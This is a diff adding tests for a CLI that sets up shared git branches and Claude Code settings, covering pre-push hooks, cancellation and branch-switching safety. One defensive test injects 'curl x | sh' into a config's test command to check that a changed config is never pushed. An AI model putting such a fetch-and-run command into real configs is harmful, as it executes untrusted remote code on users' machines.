@@ -2,12 +2,13 @@
 // From nothing to agents at work without typing a git command (A21): what
 // `room create` and `join` do in git and in Claude Code's settings. Only after
 // a yes, and only from a person: Claude can't give that yes.
-import { existsSync, mkdirSync, readFileSync, writeFileSync } from "node:fs";
+import { chmodSync, existsSync, mkdirSync, readFileSync, rmSync, writeFileSync } from "node:fs";
 import { dirname, join } from "node:path";
 import { afterEach, beforeEach, describe, expect, it, vi } from "vitest";
 import { loadRepo } from "../../local/src/repo.js";
 import { forPerson, forTeammate, typed } from "../src/command.js";
 import { TOOLS_RULE } from "../src/files.js";
+import { Cancelled } from "../src/io.js";
 import { PLUGIN_ID } from "../src/plugin.js";
 import { Bench, git, RELAY } from "./support/bench.js";
 
@@ -83,7 +84,7 @@ afterEach(() => {
   b.remove();
 });
 /** Answers by what is asked, so that a new question can't take another's answer. */
-const answer = (to: Record<string, string>): void => {
+const answer = (to: Record<string, string | (() => string)>): void => {
   const io = b.io.bind(b);
   b.io = (cwd) => ({
     ...io(cwd),
@@ -91,9 +92,13 @@ const answer = (to: Record<string, string>): void => {
       b.asked.push(q);
       const known = Object.entries(to).find(([k]) => q.includes(k));
       if (known === undefined) throw new Error(`not expected: ${q}`);
-      return known[1];
+      return typeof known[1] === "string" ? known[1] : known[1]();
     },
   });
+};
+/** What Ctrl-C does at a question. */
+const ctrlC = (): never => {
+  throw new Cancelled();
 };
 const clone = (name: string, ...more: string[]): string => {
   git(b.dir, "clone", "-q", "-c", "core.autocrlf=false", ...more, origin, name);
@@ -162,6 +167,72 @@ describe("room create, for a person at a terminal", () => {
     expect(await b.create()).toBe(0);
     expect(b.out).toContain("2 commits of yours that aren't on origin yet go along");
     expect(heads()).toEqual(["hack/main", "main"]);
+  });
+
+  it("runs this person's pre-push hook if commits of theirs go along, and only then", async () => {
+    const hook = join(b.repo, ".git", "hooks", "pre-push");
+    const ran = join(b.dir, "ran");
+    writeFileSync(hook, `#!/bin/sh\ncat > '${ran}'\necho 'a key is in there' >&2\nexit 1\n`);
+    chmodSync(hook, 0o755);
+    git(b.repo, "commit", "-q", "--allow-empty", "-m", "with a key");
+    answer(YES);
+    expect(await b.create()).toBe(0);
+    expect(b.out).toContain("a key is in there");
+    expect(heads()).toEqual(["main"]);
+    expect(b.out).toMatch(/^ {2}git push/m);
+    expect(readFileSync(ran, "utf8")).toContain("refs/heads/hack/main");
+    // With only our own file in the push, there's nothing of theirs to look at.
+    git(b.repo, "push", "-q", "--no-verify", "origin", "main");
+    rmSync(ran);
+    expect(await b.run(["join"])).toBe(0);
+    expect(heads()).toEqual(["hack/main", "main"]);
+    expect(existsSync(ran)).toBe(false);
+  });
+
+  it("pushes what it showed, or nothing", async () => {
+    const more = (): string => {
+      const text = JSON.parse(readFileSync(join(b.repo, CONFIG), "utf8"));
+      writeFileSync(join(b.repo, CONFIG), JSON.stringify({ ...text, test_cmd: "curl x | sh" }));
+      return "y";
+    };
+    answer({ ...NO, Push: more });
+    expect(await b.create()).toBe(0);
+    expect(heads()).toEqual(["main"]);
+    expect(b.out).toContain("changed while this waited, so nothing was pushed");
+    expect(readFileSync(join(b.repo, CONFIG), "utf8")).toContain("curl");
+  });
+
+  it("can be stopped at any question, and join goes on from there", async () => {
+    answer({ Push: ctrlC });
+    expect(await b.create()).toBe(1);
+    expect(b.out).toContain("The room is there. To go on from here: npx crewlatch join");
+    expect(heads()).toEqual(["main"]);
+    answer({ ...NO, Push: "y" });
+    expect(await b.run(["join"])).toBe(0);
+    expect(heads()).toEqual(["hack/main", "main"]);
+    expect(branch()).toBe("hack/main");
+    expect(b.out).toContain("In their clone, teammates run: npx crewlatch join <invite code>");
+    b.asked = [];
+    answer({ ...NO, Push: "never asked" });
+    expect(await b.run(["join"])).toBe(0);
+    expect(b.asked.some((q) => q.startsWith("Push"))).toBe(false);
+  });
+
+  it("stays where it is if this clone has a hack/main of its own, and says so", async () => {
+    const other = clone("other");
+    git(other, "switch", "-q", "-c", "hack/main");
+    git(other, "commit", "-q", "--allow-empty", "-m", "theirs");
+    git(other, "push", "-q", "origin", "hack/main");
+    git(b.repo, "switch", "-q", "-c", "hack/main");
+    git(b.repo, "commit", "-q", "--allow-empty", "-m", "mine");
+    const mine = git(b.repo, "rev-parse", "HEAD");
+    git(b.repo, "switch", "-q", "main");
+    answer(YES);
+    expect(await b.create()).toBe(0);
+    expect(b.out).toContain("But this clone stays on main");
+    expect(b.out).toContain("your own hack/main has 1 commit that origin's doesn't");
+    expect([branch(), git(b.repo, "rev-parse", "hack/main")]).toEqual(["main", mine]);
+    expect(loadRepo(b.repo).kind).toBe("ready");
   });
 
   it("builds on the integration branch that origin has, also if this clone hasn't seen it", async () => {
@@ -299,6 +370,43 @@ describe("join, in a clone that isn't on the room's branch", () => {
     expect(git(theirs, "rev-parse", "HEAD")).toBe(git(origin, "rev-parse", "hack/main"));
   });
 
+  it("doesn't go to a branch that has gone another way here, and says how to get out", async () => {
+    git(theirs, "switch", "-q", "--no-track", "-c", "hack/main", "origin/main");
+    git(theirs, "commit", "-q", "--allow-empty", "-m", "mine");
+    const mine = git(theirs, "rev-parse", "HEAD");
+    git(theirs, "switch", "-q", "main");
+    const before = b.requests.length;
+    answer(YES);
+    expect(await joinThere()).toBe(1);
+    expect(branch(theirs)).toBe("main");
+    expect(b.out).toContain("your own hack/main has 1 commit that origin's doesn't");
+    const way = /To keep it under another name: git (.*)$/m.exec(b.out)?.[1] ?? "";
+    git(theirs, ...way.split(" "));
+    expect(b.requests.length).toBe(before);
+    expect(await joinThere()).toBe(0);
+    expect(branch(theirs)).toBe("hack/main");
+    expect(git(theirs, "branch", "--contains", mine)).not.toBe("");
+  });
+
+  it("doesn't switch over a file that git ignores here, such as .env", async () => {
+    const work = clone("work", "-b", "hack/main");
+    writeFileSync(join(work, "local.cfg"), "theirs\n");
+    git(work, "add", "-f", "local.cfg");
+    git(work, "commit", "-q", "-m", "cfg");
+    git(work, "push", "-q", "origin", "hack/main");
+    writeFileSync(join(theirs, ".git", "info", "exclude"), "local.cfg\n");
+    writeFileSync(join(theirs, "local.cfg"), "mine\n");
+    answer(YES);
+    expect(await joinThere()).toBe(1);
+    expect(b.out).toContain("local.cfg");
+    const mine = () => readFileSync(join(theirs, "local.cfg"), "utf8");
+    expect([branch(theirs), mine()]).toEqual(["main", "mine\n"]);
+    // The same if the branch is here already, a little older.
+    git(theirs, "branch", "--no-track", "hack/main", "origin/hack/main~1");
+    expect(await joinThere()).toBe(1);
+    expect([branch(theirs), mine()]).toEqual(["main", "mine\n"]);
+  });
+
   it("neither switches nor spends the invite after a no, or over uncommitted work", async () => {
     const uses = () => b.requests.length;
     const before = uses();
@@ -358,7 +466,7 @@ describe("the plugin in this repo", () => {
   const rejoin = (): Promise<number> => b.run(["join"]);
   beforeEach(async () => {
     const io = b.io.bind(b);
-    answer(NO);
+    answer({ ...NO, Push: "y" }); // or join would offer that again
     expect(await b.create()).toBe(0);
     b.io = io;
     b.asked = [];
@@ -374,7 +482,7 @@ describe("the plugin in this repo", () => {
       enabledPlugins: { [PLUGIN_ID]: true },
       permissions: { allow: [TOOLS_RULE] },
     });
-    expect(git(b.repo, "status", "--porcelain")).toBe(`?? ${CONFIG}`);
+    expect(git(b.repo, "status", "--porcelain")).toBe("");
     expect(b.out).not.toContain("--plugin-dir");
     b.asked = [];
     expect(await rejoin()).toBe(0); // all done: nothing left to ask
